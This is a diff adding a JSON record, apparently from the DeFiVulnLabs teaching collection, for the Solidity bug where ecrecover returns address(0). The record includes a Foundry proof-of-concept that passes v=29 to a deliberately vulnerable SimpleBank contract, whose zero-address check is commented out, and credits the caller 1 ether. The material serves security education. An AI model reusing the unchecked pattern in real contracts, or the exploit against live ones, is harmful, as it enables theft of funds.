@@ -1,0 +1,22 @@
+{
+  "id": "defivuln_ecrecover_returns_add",
+  "slug": "ecrecoverreturn_ecrecoverreturn",
+  "vuln_type": "Ecrecover Returns Address(0)",
+  "protocol_name": "ecRecover returns address0",
+  "attack_date": "2026-04-13",
+  "tags": [
+    "DeFiVulnLabs",
+    "defivulnlabs",
+    "vulnerability-example",
+    "solidity"
+  ],
+  "attack_primitives": [],
+  "aliases": [],
+  "description": "In the SimpleBank contract, the transfer function takes a message hash and a signature (v, r, s values) as inputs. It recovers the signer address and checks if it equals Admin. The vulnerability lies in the fact that the ecrecover function may return a 0x0 address when the signature parameters are invali, If v value isn't 27 or 28. it will return address(0). Mitigation: Verify that the result from ecrecover isn't 0 or instead use OpenZeppelin’s ECDSA library. REF: https://twitter.com/1nf0s3cpt/s",
+  "poc_template": "// SPDX-License-Identifier: MIT\npragma solidity ^0.8.18;\n\nimport \"forge-std/Test.sol\";\n\n/*\nName: ecrecover returns address(0)\n\nDescription:\nIn the SimpleBank contract, the transfer function takes a message hash and a signature (v, r, s values) as inputs.\nIt recovers the signer address and checks if it equals Admin. The vulnerability lies in the fact \nthat the ecrecover function may return a 0x0 address when the signature parameters \nare invali, If v value isn't 27 or 28. it will return address(0).\n\nMitigation:  \nVerify that the result from ecrecover isn't 0 or instead use OpenZeppelin’s ECDSA library.\n\nREF:\nhttps://twitter.com/1nf0s3cpt/status/1674268926761668608\nhttps://github.com/code-423n4/2021-09-swivel-findings/issues/61\nhttps://github.com/Kaiziron/numen_ctf_2023_writeup/blob/main/wallet.md\n*/\n\ncontract ContractTest is Test {\n    SimpleBank SimpleBankContract;\n\n    function setUp() public {\n        SimpleBankContract = new SimpleBank();\n    }\n\n    function testecRecover() public {\n        emit log_named_decimal_uint(\n            \"Before exploiting, my balance\",\n            SimpleBankContract.getBalance(address(this)),\n            18\n        );\n        bytes32 _hash = keccak256(\n            abi.encodePacked(\"\\x19Ethereum Signed Message:\\n32\")\n        );\n        (, bytes32 r, bytes32 s) = vm.sign(1, _hash);\n\n        // If v value isn't 27 or 28. it will return address(0)\n        uint8 v = 29;\n        SimpleBankContract.transfer(address(this), 1 ether, _hash, v, r, s);\n\n        emit log_named_decimal_uint(\n            \"After exploiting, my balance\",\n            SimpleBankContract.getBalance(address(this)),\n            18\n        );\n    }\n\n    receive() external payable {}\n}\n\ncontract SimpleBank {\n    mapping(address => uint256) private balances;\n    address Admin; //default is address(0)\n\n    function getBalance(address _account) public view returns (uint256) {\n        return balances[_account];\n    }\n\n    function recoverSignerAddress(\n        bytes32 _hash,\n        uint8 _v,\n        bytes32 _r,\n        bytes32 _s\n    ) private pure returns (address) {\n        address recoveredAddress = ecrecover(_hash, _v, _r, _s);\n        return recoveredAddress;\n    }\n\n    function transfer(\n        address _to,\n        uint256 _amount,\n        bytes32 _hash,\n        uint8 _v,\n        bytes32 _r,\n        bytes32 _s\n    ) public {\n        require(_to != address(0), \"Invalid recipient address\");\n\n        address signer = recoverSignerAddress(_hash, _v, _r, _s);\n        console.log(\"signer\", signer);\n        //Mitigation\n        //require(signer != address(0), \"Invalid signature\");\n        require(signer == Admin, \"Invalid signature\");\n\n        balances[_to] += _amount;\n    }\n}",
+  "metadata": {
+    "source_repo": "DeFiVulnLabs",
+    "sol_path": "src/test/ecrecover.sol",
+    "mitigation": "Verify that the result from ecrecover isn't 0 or instead use OpenZeppelin’s ECDSA library. REF: https://twitter.com/1nf0s3cpt/status/1674268926761668608 https://github.com/code-423n4/2021-09-swivel-findings/issues/61 https://github.com/Kaiziron/numen_ctf_2023_writeup/blob/main/wallet.md"
+  }
+}
